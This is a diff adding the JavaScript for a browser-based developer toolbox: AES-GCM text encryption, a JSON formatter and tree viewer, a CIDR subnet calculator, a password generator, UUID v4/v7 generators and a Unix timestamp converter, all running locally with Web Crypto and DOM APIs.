+  if (!input) { status.appendChild(makeBadge('warn', 'Input required')); status.appendChild(document.createTextNode(mode === 'encrypt' ? ' Enter text to encrypt above, then click Encrypt / Decrypt.' : ' Paste ciphertext to decrypt above, then click Encrypt / Decrypt.')); return; }
+  out.classList.remove('empty');
+  clearChildren(status);
+  status.appendChild(makeSpinner(mode === 'encrypt' ? 'Encrypting...' : 'Decrypting...'));
+  try {
+    if (mode === 'encrypt') {
+      const salt = crypto.getRandomValues(new Uint8Array(16));
+      const iv = crypto.getRandomValues(new Uint8Array(12));
+      const key = await deriveAesKey(pass, salt);
+      const ct = await crypto.subtle.encrypt({ name: 'AES-GCM', iv }, key, new TextEncoder().encode(input));
+      const combined = new Uint8Array(salt.length + iv.length + ct.byteLength);
+      combined.set(salt, 0);
+      combined.set(iv, salt.length);
+      combined.set(new Uint8Array(ct), salt.length + iv.length);
+      out.textContent = bufToB64(combined.buffer);
+      clearChildren(status);
+      status.appendChild(makeBadge('ok', 'Encrypted'));
+    } else {
+      const combined = b64ToBuf(input);
+      if (combined.length < 29) throw new Error('Ciphertext too short');
+      const salt = combined.slice(0, 16);
+      const iv = combined.slice(16, 28);
+      const ct = combined.slice(28);
+      const key = await deriveAesKey(pass, salt);
+      const pt = await crypto.subtle.decrypt({ name: 'AES-GCM', iv }, key, ct);
+      out.textContent = new TextDecoder().decode(pt);
+      clearChildren(status);
+      status.appendChild(makeBadge('ok', 'Decrypted'));
+    }
+  } catch (e) {
+    out.textContent = '';
+    out.classList.add('empty');
+    clearChildren(status);
+    status.appendChild(makeBadge('err', 'Error'));
+    status.appendChild(document.createTextNode(' ' + e.message));
+  }
+});
+$('aesClear').addEventListener('click', () => {
+  $('aesInput').value = ''; $('aesOutput').textContent = 'Output will appear here.';
+  $('aesOutput').classList.add('empty'); clearChildren($('aesStatus'));
+});
+$('aesCopy').addEventListener('click', async () => {
+  const t = $('aesOutput').textContent;
+  if (!t || t === 'Output will appear here.') return toast('Nothing to copy');
+  toast(await copyText(t) ? 'Copied!' : 'Failed');
+});
+
+/* ============================================================
+   8. JSON PARSER
+   ============================================================ */
+const jsonInput = $('jsonInput'), jsonOutput = $('jsonOutput'),
+      jsonFormatted = $('jsonFormatted'), jsonTree = $('jsonTree');
+let jsonLastText = '', jsonLastValue = null;
+
+function jsonEscapeHtml(s) {
+  return String(s).replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+}
+function jsonEscapeAttr(s) {
+  return String(s).replace(/&/g,'&amp;').replace(/"/g,'&quot;').replace(/</g,'&lt;');
+}
+function jsonPosToLineCol(str, pos) {
+  let line = 1, col = 1;
+  for (let i = 0; i < pos && i < str.length; i++) {
+    if (str[i] === '\n') { line++; col = 1; } else { col++; }
+  }
+  return { line, col };
+}
+function jsonShowError(title, body) {
+  jsonLastText = ''; jsonLastValue = null; jsonPathMap.clear();
+  jsonFormatted.innerHTML = `<div class="error-msg"><strong>${jsonEscapeHtml(title)}</strong><br>${jsonEscapeHtml(body)}</div>`;
+  jsonTree.innerHTML = '<span class="muted">Tree view unavailable while JSON is invalid.</span>';
+  const jstatus = $('jsonStatus');
+  clearChildren(jstatus);
+  jstatus.appendChild(makeBadge('err', 'Invalid JSON'));
+}
+function jsonKeySegment(key) {
+  return key.includes('.') ? `["${key}"]` : `.${key}`;
+}
+function jsonFormatValue(value, indent, path) {
+  const pad = '  '.repeat(indent), padInner = '  '.repeat(indent + 1);
+  if (value === null) return '<span style="color:var(--text-dim);">null</span>';
+  const t = typeof value;
+  if (t === 'string') return `<span style="color:var(--success);">${jsonEscapeHtml(JSON.stringify(value))}</span>`;
+  if (t === 'number') return `<span style="color:var(--warning);">${value}</span>`;
+  if (t === 'boolean') return `<span style="color:var(--accent);">${value}</span>`;
+  if (Array.isArray(value)) {
+    if (value.length === 0) return '<span style="color:var(--text-dim);">[]</span>';
+    const items = value.map((v, i) => {
+      const comma = i < value.length - 1 ? '<span style="color:var(--text-dim);">,</span>' : '';
+      return `${padInner}${jsonFormatValue(v, indent + 1, `${path}[${i}]`)}${comma}`;
+    });
+    return `<span class="json-region" data-path="${jsonEscapeAttr(path)}" style="color:var(--text-dim);">[</span>\n${items.join('\n')}\n${pad}<span style="color:var(--text-dim);">]</span>`;
+  }
+  if (t === 'object') {
+    const keys = Object.keys(value);
+    if (keys.length === 0) return '<span style="color:var(--text-dim);">{}</span>';
+    const entries = keys.map((k, i) => {
+      const comma = i < keys.length - 1 ? '<span style="color:var(--text-dim);">,</span>' : '';
+      return `${padInner}<span style="color:var(--accent);">${jsonEscapeHtml(JSON.stringify(k))}</span> ${jsonFormatValue(value[k], indent + 1, path + jsonKeySegment(k))}${comma}`;
+    });
+    return `<span class="json-region" data-path="${jsonEscapeAttr(path)}" style="color:var(--text-dim);">{</span>\n${entries.join('\n')}\n${pad}<span style="color:var(--text-dim);">}</span>`;
+  }
+  return jsonEscapeHtml(String(value));
+}
+const jsonPathMap = new Map(); // path -> { region, row }; keyed lookup avoids CSS-selector escaping issues
+function jsonRenderFormatted(value) {
+  jsonFormatted.innerHTML = jsonFormatValue(value, 0, '$root');
+  jsonLastText = JSON.stringify(value, null, 2);
+  jsonFormatted.querySelectorAll('.json-region').forEach(el => {
+    const p = el.dataset.path;
+    if (!jsonPathMap.has(p)) jsonPathMap.set(p, {});
+    jsonPathMap.get(p).region = el;
+  });
+}
+function jsonValueType(v) {
+  if (v === null) return 'null';
+  if (Array.isArray(v)) return 'array';
+  return typeof v;
+}
+function jsonPrimitivePreview(v) {
+  if (v === null) return '<span style="color:var(--text-dim);">null</span>';
+  if (typeof v === 'string') {
+    const shown = v.length > 40 ? v.slice(0, 37) + '…' : v;
+    return `<span style="color:var(--success);">${jsonEscapeHtml(JSON.stringify(shown))}</span>`;
+  }
+  if (typeof v === 'number') return `<span style="color:var(--warning);">${v}</span>`;
+  if (typeof v === 'boolean') return `<span style="color:var(--accent);">${v}</span>`;
+  return jsonEscapeHtml(String(v));
+}
+function jsonBuildNode(key, value, path, isRoot) {
+  const node = document.createElement('div');
+  node.style.marginLeft = isRoot ? '0' : '18px';
+  const row = document.createElement('div');
+  row.style.display = 'flex';
+  row.style.alignItems = 'baseline';
+  row.style.gap = '6px';
+  row.style.padding = '2px 4px';
+  row.style.borderRadius = '4px';
+  row.style.cursor = 'pointer';
+  row.dataset.path = path;
+  if (!jsonPathMap.has(path)) jsonPathMap.set(path, {});
+  jsonPathMap.get(path).row = row;
+  row.addEventListener('mouseenter', () => row.style.background = 'var(--bg-elev-2)');
+  row.addEventListener('mouseleave', () => { if (!row.classList.contains('json-hl')) row.style.background = ''; });
+  node.appendChild(row);
+
+  const toggle = document.createElement('span');
+  toggle.style.width = '14px';
+  toggle.style.textAlign = 'center';
+  toggle.style.color = 'var(--text-dim)';
+  toggle.style.flexShrink = '0';
+  row.appendChild(toggle);
+
+  const keyEl = document.createElement('span');
+  keyEl.style.color = 'var(--accent)';
+  keyEl.textContent = isRoot ? 'root' : key;
+  row.appendChild(keyEl);
+  if (!isRoot) {
+    const colon = document.createElement('span');
+    colon.textContent = ':'; colon.style.color = 'var(--text-dim)'; colon.style.marginRight = '4px';
+    row.appendChild(colon);
+  }
+
+  const badge = document.createElement('span');
+  badge.style.fontSize = '10px';
+  badge.style.textTransform = 'uppercase';
+  badge.style.letterSpacing = '0.4px';
+  badge.style.padding = '1px 5px';
+  badge.style.borderRadius = '4px';
+  badge.style.background = 'var(--bg-elev-2)';
+  badge.style.color = 'var(--text-dim)';
+  badge.style.flexShrink = '0';
+  badge.textContent = jsonValueType(value);
+  row.appendChild(badge);
+
+  const preview = document.createElement('span');
+  preview.style.color = 'var(--text-dim)';
+  preview.style.whiteSpace = 'pre';
+  preview.style.overflow = 'hidden';
+  preview.style.textOverflow = 'ellipsis';
+  row.appendChild(preview);
+
+  const children = document.createElement('div');
+  node.appendChild(children);
+
+  let hasChildren = false;
+  if (Array.isArray(value)) {
+    preview.textContent = `Array(${value.length})`;
+    if (value.length === 0) { toggle.style.visibility = 'hidden'; row.style.cursor = 'default'; }
+    else { hasChildren = true; toggle.textContent = '▼';
+      value.forEach((v, i) => children.appendChild(jsonBuildNode(String(i), v, `${path}[${i}]`, false))); }
+  } else if (value !== null && typeof value === 'object') {
+    const keys = Object.keys(value);
+    preview.textContent = `Object{${keys.length}}`;
+    if (keys.length === 0) { toggle.style.visibility = 'hidden'; row.style.cursor = 'default'; }
+    else { hasChildren = true; toggle.textContent = '▼';
+      keys.forEach(k => children.appendChild(jsonBuildNode(k, value[k], path + jsonKeySegment(k), false))); }
+  } else {
+    toggle.style.visibility = 'hidden';
+    row.style.cursor = 'default';
+    preview.innerHTML = jsonPrimitivePreview(value);
+  }
+
+  row.addEventListener('click', () => {
+    if (hasChildren) {
+      const collapsed = children.style.display === 'none';
+      children.style.display = collapsed ? '' : 'none';
+      toggle.textContent = collapsed ? '▼' : '▶';
+    }
+    jsonHighlightPath(path);
+  });
+  return node;
+}
+function jsonRenderTree(value) {
+  jsonTree.innerHTML = '';
+  jsonTree.appendChild(jsonBuildNode('$root', value, '$root', true));
+}
+function jsonHighlightPath(path) {
+  jsonFormatted.querySelectorAll('.json-region.active').forEach(el => el.classList.remove('active'));
+  jsonTree.querySelectorAll('.json-hl').forEach(el => { el.classList.remove('json-hl'); el.style.background = ''; });
+  const entry = jsonPathMap.get(path);
+  if (!entry) return;
+  if (entry.region) { entry.region.classList.add('active'); entry.region.style.background = 'var(--highlight)'; entry.region.scrollIntoView({ block: 'center', behavior: 'smooth' }); }
+  if (entry.row) { entry.row.classList.add('json-hl'); entry.row.style.background = 'var(--highlight)'; }
+}
+function jsonParse() {
+  const raw = jsonInput.value.trim();
+  if (!raw) { jsonShowError('Input is empty', 'Paste or type some JSON, then click Format / Parse.'); return; }
+  let value;
+  try { value = JSON.parse(raw); }
+  catch (err) {
+    const msg = err.message || String(err);
+    const m = msg.match(/position\s+(\d+)/);
+    let posText = '';
+    if (m) { const pos = parseInt(m[1], 10); const { line, column } = jsonPosToLineCol(raw, pos); posText = `Line ${line}, Column ${column} (char ${pos})`; }
+    jsonShowError('Invalid JSON', msg + (posText ? `\n${posText}` : ''));
+    return;
+  }
+  jsonPathMap.clear();
+  jsonLastValue = value;
+  jsonRenderFormatted(value);
+  jsonRenderTree(value);
+  jsonOutput.textContent = jsonLastText;
+  const jstatus = $('jsonStatus');
+  clearChildren(jstatus);
+  jstatus.appendChild(makeBadge('ok', 'Valid'));
+}
+$('jsonParse').addEventListener('click', jsonParse);
+$('jsonMinify').addEventListener('click', () => {
+  const raw = jsonInput.value.trim();
+  if (!raw) { toast('Nothing to minify'); return; }
+  try { jsonOutput.textContent = JSON.stringify(JSON.parse(raw)); jsonLastText = jsonOutput.textContent; const jstatus = $('jsonStatus'); clearChildren(jstatus); jstatus.appendChild(makeBadge('ok', 'Minified')); }
+  catch (e) { jsonShowError('Invalid JSON', e.message); }
+});
+$('jsonCopy').addEventListener('click', async () => {
+  if (!jsonLastText) { toast('Nothing to copy'); return; }
+  toast(await copyText(jsonLastText) ? 'Copied!' : 'Copy failed');
+});
+$('jsonClear').addEventListener('click', () => {
+  jsonInput.value = ''; jsonOutput.textContent = ''; jsonFormatted.innerHTML = ''; jsonTree.innerHTML = '';
+  jsonLastText = ''; jsonLastValue = null; jsonPathMap.clear(); clearChildren($('jsonStatus'));
+  jsonInput.focus();
+});
+document.querySelectorAll('.json-view').forEach(btn => {
+  btn.addEventListener('click', () => {
+    document.querySelectorAll('.json-view').forEach(b => b.classList.remove('active'));
+    btn.classList.add('active');
+    const v = btn.dataset.jview;
+    jsonFormatted.style.display = v === 'formatted' ? '' : 'none';
+    jsonTree.style.display = v === 'tree' ? '' : 'none';
+  });
+});
+jsonInput.addEventListener('keydown', e => {
+  if ((e.ctrlKey || e.metaKey) && e.key === 'Enter') { e.preventDefault(); jsonParse(); }
+});
+
+/* ============================================================
+   9. SUBNET / CIDR CALCULATOR
+   ============================================================ */
+function ipToInt(ip) {
+  const parts = ip.split('.');
+  if (parts.length !== 4) throw new Error('Invalid IPv4 address');
+  let n = 0;
+  for (let i = 0; i < 4; i++) {
+    const oct = parseInt(parts[i], 10);
+    if (!Number.isFinite(oct) || oct < 0 || oct > 255 || String(oct) !== parts[i].trim()) {
+      throw new Error('Invalid octet: "' + parts[i] + '"');
+    }
+    n = (n * 256) + oct;
+  }
+  return n >>> 0;
+}
+function intToIp(n) {
+  n = n >>> 0;
+  return [(n >>> 24) & 255, (n >>> 16) & 255, (n >>> 8) & 255, n & 255].join('.');
+}
+function prefixToMask(prefix) {
+  if (prefix < 0 || prefix > 32) throw new Error('Prefix must be 0-32');
+  return prefix === 0 ? 0 : (0xFFFFFFFF << (32 - prefix)) >>> 0;
+}
+function ipClass(firstOctet) {
+  if (firstOctet < 128) return 'A';
+  if (firstOctet < 192) return 'B';
+  if (firstOctet < 224) return 'C';
+  if (firstOctet < 240) return 'D (multicast)';
+  return 'E (reserved)';
+}
+function isPrivate(ipInt) {
+  const a = (ipInt >>> 24) & 255;
+  const b = (ipInt >>> 16) & 255;
+  if (a === 10) return true;
+  if (a === 172 && b >= 16 && b <= 31) return true;
+  if (a === 192 && b === 168) return true;
+  return false;
+}
+function parseCidr(input) {
+  const s = input.trim();
+  const m = s.match(/^(\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3})(?:\/(\d{1,2}))?$/);
+  if (!m) throw new Error('Enter IP in CIDR notation, e.g. 192.168.1.0/24');
+  const ip = ipToInt(m[1]);
+  const prefix = m[2] !== undefined ? parseInt(m[2], 10) : 32;
+  if (prefix < 0 || prefix > 32) throw new Error('Prefix must be 0-32');
+  return { ip, prefix, ipStr: m[1] };
+}
+function cidrCalculate() {
+  const status = $('cidrStatus');
+  const results = $('cidrResults');
+  const subnetsEl = $('cidrSubnets');
+  clearChildren(status); clearChildren(results); clearChildren(subnetsEl);
+  try {
+    const { ip, prefix, ipStr } = parseCidr($('cidrInput').value);
+    const mask = prefixToMask(prefix);
+    const wildcard = (~mask) >>> 0;
+    const network = (ip & mask) >>> 0;
+    const broadcast = (network | wildcard) >>> 0;
+    const totalAddrs = Math.pow(2, 32 - prefix);
+    let usableHosts, firstUsable, lastUsable;
+    if (prefix >= 32) { usableHosts = 1; firstUsable = network; lastUsable = network; }
+    else if (prefix === 31) { usableHosts = 2; firstUsable = network; lastUsable = broadcast; }
+    else { usableHosts = totalAddrs - 2; firstUsable = (network + 1) >>> 0; lastUsable = (broadcast - 1) >>> 0; }
+    const firstOctet = (network >>> 24) & 255;
+    const binMask = mask.toString(2).padStart(32, '0').match(/.{8}/g).join('.');
+    const rows = [
+      ['Address', ipStr],
+      ['CIDR notation', intToIp(network) + '/' + prefix],
+      ['Network address', intToIp(network)],
+      ['Broadcast address', intToIp(broadcast)],
+      ['Subnet mask', intToIp(mask)],
+      ['Wildcard mask', intToIp(wildcard)],
+      ['Prefix length', '/' + prefix],
+      ['IP class', ipClass(firstOctet)],
+      ['Private / Public', isPrivate(network) ? 'Private (RFC 1918)' : 'Public'],
+      ['Total addresses', totalAddrs.toLocaleString()],
+      ['Usable hosts', usableHosts.toLocaleString()],
+      ['First usable host', intToIp(firstUsable)],
+      ['Last usable host', intToIp(lastUsable)],
+      ['Binary subnet mask', binMask],
+    ];
+    const table = renderTableSafe(rows);
+    results.appendChild(table);
+    status.appendChild(makeBadge('ok', 'Calculated'));
+
+    const splitVal = $('cidrSplit').value.trim();
+    if (splitVal) {
+      const newPrefix = parseInt(splitVal, 10);
+      if (!Number.isFinite(newPrefix) || newPrefix < prefix || newPrefix > 32) {
+        subnetsEl.appendChild(makeBadge('err', 'Invalid split prefix'));
+        subnetsEl.appendChild(document.createTextNode(' Must be between /' + prefix + ' and /32.'));
+        return;
+      }
+      if (newPrefix === prefix) {
+        subnetsEl.appendChild(makeMuted('Split prefix equals network prefix — no subdivision.'));
+        return;
+      }
+      const blockSize = Math.pow(2, 32 - newPrefix);
+      const count = Math.pow(2, newPrefix - prefix);
+      const maxShow = 256;
+      let html = '<div class="muted" style="font-size:12px; margin-bottom:8px;">' + count.toLocaleString() + ' subnets of /' + newPrefix + ' (' + blockSize.toLocaleString() + ' addresses each)' + (count > maxShow ? ' — showing first ' + maxShow : '') + ':</div>';
+      html += '<table class="results"><thead><tr><th>#</th><th>Network</th><th>Usable range</th><th>Broadcast</th></tr></thead><tbody>';
+      const show = Math.min(count, maxShow);
+      for (let i = 0; i < show; i++) {
+        const net = (network + i * blockSize) >>> 0;
+        const bcast = (net + blockSize - 1) >>> 0;
+        let first, last;
+        if (newPrefix >= 32) { first = net; last = net; }
+        else if (newPrefix === 31) { first = net; last = bcast; }
+        else { first = (net + 1) >>> 0; last = (bcast - 1) >>> 0; }
+        html += '<tr><td>' + (i + 1) + '</td><td>' + intToIp(net) + '/' + newPrefix + '</td><td>' + intToIp(first) + ' - ' + intToIp(last) + '</td><td>' + intToIp(bcast) + '</td></tr>';
+      }
+      html += '</tbody></table>';
+      const tmp = document.createElement('div'); tmp.innerHTML = html;
+      while (tmp.firstChild) subnetsEl.appendChild(tmp.firstChild);
+    }
+  } catch (e) {
+    clearChildren(status);
+    status.appendChild(makeBadge('err', 'Error'));
+    status.appendChild(document.createTextNode(' ' + e.message));
+  }
+}
+$('cidrCalc').addEventListener('click', cidrCalculate);
+$('cidrInput').addEventListener('keydown', e => { if (e.key === 'Enter') { e.preventDefault(); cidrCalculate(); } });
+$('cidrClear').addEventListener('click', () => {
+  $('cidrInput').value = '192.168.1.0/24';
+  $('cidrSplit').value = '';
+  clearChildren($('cidrResults'));
+  clearChildren($('cidrSubnets'));
+  clearChildren($('cidrStatus'));
+});
+$('cidrCopy').addEventListener('click', async () => {
+  const text = ($('cidrResults').innerText + '\n' + $('cidrSubnets').innerText).trim();
+  if (!text) { toast('Nothing to copy'); return; }
+  toast(await copyText(text) ? 'Copied!' : 'Copy failed');
+});
+$('cidrCalc').click();
+
+/* ============================================================
+   10. PASSWORD GENERATOR
+   ============================================================ */
+const pwLength = $('pwLength'), pwLenVal = $('pwLenVal');
+const pwOutput = $('pwOutput'), pwEntropyFill = $('pwEntropyFill');
+const pwEntropyLabel = $('pwEntropyLabel'), pwEntropyBits = $('pwEntropyBits');
+const similarChars = 'iIlL1oO0';
+
+pwLength.addEventListener('input', () => { pwLenVal.textContent = pwLength.value; });
+
+function secureRandomInt(max) {
+  if (max <= 0) return 0;
+  const range = 256 - (256 % max);
+  const arr = new Uint8Array(1);
+  let val;
+  do { crypto.getRandomValues(arr); val = arr[0]; } while (val >= range);
+  return val % max;
+}
+
+function generatePassword() {
+  let pool = '';
+  if ($('pwUpper').checked) pool += 'ABCDEFGHIJKLMNOPQRSTUVWXYZ';
+  if ($('pwLower').checked) pool += 'abcdefghijklmnopqrstuvwxyz';
+  if ($('pwNumbers').checked) pool += '0123456789';
+  if ($('pwSymbols').checked) pool += '!@#$%^&*()_+-=[]{}|;:,.<>?/~`';
+  if ($('pwExcludeSimilar').checked) {
+    pool = pool.split('').filter(c => !similarChars.includes(c)).join('');
+  }
+  if (!pool) {
+    pwOutput.textContent = 'Select at least one character set.';
+    pwOutput.classList.add('empty');
+    pwEntropyFill.style.width = '0%';
+    pwEntropyLabel.textContent = '—';
+    pwEntropyLabel.className = 'entropy-label';
+    pwEntropyBits.textContent = '';
+    return;
+  }
+  const len = parseInt(pwLength.value, 10);
+  let pw = '';
+  for (let i = 0; i < len; i++) pw += pool[secureRandomInt(pool.length)];
+  pwOutput.textContent = pw;
+  pwOutput.classList.remove('empty');
+
+  const entropy = len * Math.log2(pool.length);
+  let cls, label, pct;
+  if (entropy < 40) { cls = 'weak'; label = 'Weak'; pct = 25; }
+  else if (entropy < 60) { cls = 'fair'; label = 'Fair'; pct = 50; }
+  else if (entropy < 80) { cls = 'strong'; label = 'Strong'; pct = 75; }
+  else { cls = 'vstrong'; label = 'Very Strong'; pct = 100; }
+  pwEntropyFill.className = 'entropy-fill ' + cls;
+  pwEntropyFill.style.width = pct + '%';
+  pwEntropyLabel.className = 'entropy-label ' + cls;
+  pwEntropyLabel.textContent = label;
+  pwEntropyBits.textContent = Math.round(entropy) + ' bits of entropy';
+}
+
+$('pwGenerate').addEventListener('click', generatePassword);
+$('pwCopy').addEventListener('click', async () => {
+  if (pwOutput.classList.contains('empty')) { toast('Nothing to copy'); return; }
+  toast(await copyText(pwOutput.textContent) ? 'Copied!' : 'Copy failed');
+});
+
+/* ============================================================
+   11. UUID GENERATOR
+   ============================================================ */
+const uuidOutput = $('uuidOutput');
+
+function uuidV4() {
+  if (crypto.randomUUID) return crypto.randomUUID();
+  const b = new Uint8Array(16);
+  crypto.getRandomValues(b);
+  b[6] = (b[6] & 0x0f) | 0x40;
+  b[8] = (b[8] & 0x3f) | 0x80;
+  const h = Array.from(b, x => x.toString(16).padStart(2, '0'));
+  return h.slice(0,4).join('') + '-' + h.slice(4,6).join('') + '-' + h.slice(6,8).join('') + '-' + h.slice(8,10).join('') + '-' + h.slice(10,16).join('');
+}
+
+function uuidV7() {
+  const ts = Date.now();
+  const tsHi = Math.floor(ts / 0x100000000);
+  const tsLo = ts & 0xffffffff;
+  const rand = new Uint8Array(10);
+  crypto.getRandomValues(rand);
+  const b = new Uint8Array(16);
+  const dv = new DataView(b.buffer);
+  dv.setUint32(0, tsHi);
+  dv.setUint32(4, tsLo);
+  b[6] = (rand[0] & 0x0f) | 0x70;
+  b[7] = rand[1];
+  b[8] = (rand[2] & 0x3f) | 0x80;
+  for (let i = 0; i < 7; i++) b[9 + i] = rand[3 + i];
+  const h = Array.from(b, x => x.toString(16).padStart(2, '0'));
+  return h.slice(0,4).join('') + '-' + h.slice(4,6).join('') + '-' + h.slice(6,8).join('') + '-' + h.slice(8,10).join('') + '-' + h.slice(10,16).join('');
+}
+
+function generateUuids() {
+  const ver = $('uuidVer').value;
+  const count = Math.min(Math.max(parseInt($('uuidCount').value, 10) || 1, 1), 100);
+  const uuids = [];
+  for (let i = 0; i < count; i++) uuids.push(ver === 'v7' ? uuidV7() : uuidV4());
+  uuidOutput.textContent = uuids.join('\n');
+  uuidOutput.classList.remove('empty');
+  toast(count + ' UUID' + (count > 1 ? 's' : '') + ' generated');
+}
+
+$('uuidGenerate').addEventListener('click', generateUuids);
+
+document.querySelectorAll('.num-stepper').forEach(stepper => {
+  const input = stepper.querySelector('input[type=number]');
+  const min = parseInt(input.min, 10) || 0;
+  const max = parseInt(input.max, 10) || 999999;
+  const sync = () => {
+    stepper.querySelectorAll('.num-step-btn').forEach(btn => {
+      const dir = parseInt(btn.dataset.step, 10);
+      const v = parseInt(input.value, 10) || 0;
+      btn.disabled = (dir < 0 && v <= min) || (dir > 0 && v >= max);
+    });
+  };
+  stepper.querySelectorAll('.num-step-btn').forEach(btn => {
+    btn.addEventListener('click', () => {
+      const dir = parseInt(btn.dataset.step, 10);
+      const v = parseInt(input.value, 10) || 0;
+      input.value = Math.min(Math.max(v + dir, min), max);
+      input.dispatchEvent(new Event('input', { bubbles: true }));
+      sync();
+    });
+  });
+  input.addEventListener('input', () => {
+    const v = parseInt(input.value, 10);
+    if (Number.isFinite(v) && v > max) input.value = max;
+    if (Number.isFinite(v) && v < min) input.value = min;
+    sync();
+  });
+  input.addEventListener('blur', () => {
+    const v = parseInt(input.value, 10);
+    if (!Number.isFinite(v) || v < min) input.value = min;
+    else if (v > max) input.value = max;
+    sync();
+  });
+  input.addEventListener('keydown', e => {
+    if (e.key === 'ArrowUp') { e.preventDefault(); input.value = Math.min((parseInt(input.value, 10) || 0) + 1, max); input.dispatchEvent(new Event('input', { bubbles: true })); }
+    if (e.key === 'ArrowDown') { e.preventDefault(); input.value = Math.max((parseInt(input.value, 10) || 0) - 1, min); input.dispatchEvent(new Event('input', { bubbles: true })); }
+  });
+  sync();
+});
+$('uuidCopy').addEventListener('click', async () => {
+  if (uuidOutput.classList.contains('empty')) { toast('Nothing to copy'); return; }
+  toast(await copyText(uuidOutput.textContent) ? 'Copied!' : 'Copy failed');
+});
+
+/* ============================================================
+   12. UNIX TIMESTAMP CONVERTER
+   ============================================================ */
+const tsUnixInput = $('tsUnixInput'), tsDateInput = $('tsDateInput');
+const tsUtc = $('tsUtc'), tsLocal = $('tsLocal'), tsIso = $('tsIso'), tsFromdate = $('tsFromdate');
+const tsNow = $('tsNow'), tsNowSub = $('tsNowSub');
+
+function pad(n) { return String(n).padStart(2, '0'); }
+function localDatetimeValue(d) {
+  return d.getFullYear() + '-' + pad(d.getMonth()+1) + '-' + pad(d.getDate()) + 'T' + pad(d.getHours()) + ':' + pad(d.getMinutes());
+}
+
+function updateFromUnix() {
+  const v = parseInt(tsUnixInput.value, 10);
+  if (!Number.isFinite(v)) {
+    tsUtc.textContent = '—'; tsLocal.textContent = '—'; tsIso.textContent = '—'; return;
+  }
+  const d = new Date(v * 1000);
+  tsUtc.textContent = d.toUTCString();
+  tsLocal.textContent = d.toLocaleString();
+  tsIso.textContent = d.toISOString();
+}
+
+function updateFromDate() {
+  const v = tsDateInput.value;
+  if (!v) { tsFromdate.textContent = '—'; return; }
+  const d = new Date(v);
+  if (isNaN(d.getTime())) { tsFromdate.textContent = '—'; return; }
+  tsFromdate.textContent = Math.floor(d.getTime() / 1000).toString();
+}
+
+function updateNow() {
+  const now = Math.floor(Date.now() / 1000);
+  tsNow.textContent = now.toString();
+  tsNowSub.textContent = new Date().toUTCString();
+}
+
+function resetToNow() {
+  const now = Math.floor(Date.now() / 1000);
+  tsUnixInput.value = now;
+  updateFromUnix();
+  const d = new Date();
+  tsDateInput.value = localDatetimeValue(d);
+  updateFromDate();
+}
+
+tsUnixInput.addEventListener('input', updateFromUnix);
+tsDateInput.addEventListener('input', updateFromDate);
+$('tsNowBtn').addEventListener('click', resetToNow);
+$('tsCopy').addEventListener('click', async () => {
+  if (!tsUnixInput.value) { toast('Nothing to copy'); return; }
+  toast(await copyText(tsUnixInput.value) ? 'Copied!' : 'Copy failed');
+});
+
+updateNow();
+setInterval(updateNow, 1000);
+resetToNow();
+
+/* ============================================================
+   SIDEBAR — mobile hamburger toggle
+   ============================================================ */
+const sidebar = $('sidebar');
+const hamburger = $('hamburger');
+const sidebarOverlay = $('sidebarOverlay');
+function openSidebar() {
+  sidebar.classList.add('open');
+  sidebarOverlay.classList.add('show');
+  hamburger.setAttribute('aria-expanded', 'true');
+}
+function closeSidebar() {
+  sidebar.classList.remove('open');
+  sidebarOverlay.classList.remove('show');
+  hamburger.setAttribute('aria-expanded', 'false');
+}
+hamburger.addEventListener('click', () => {
+  sidebar.classList.contains('open') ? closeSidebar() : openSidebar();
+});
+sidebarOverlay.addEventListener('click', closeSidebar);
+document.addEventListener('keydown', e => { if (e.key === 'Escape') closeSidebar(); });
+document.querySelectorAll('.cat-menu [data-tab]').forEach(li => {
+  li.addEventListener('click', () => closeSidebar());
+});
+
+</script>
+</body>
+</html>
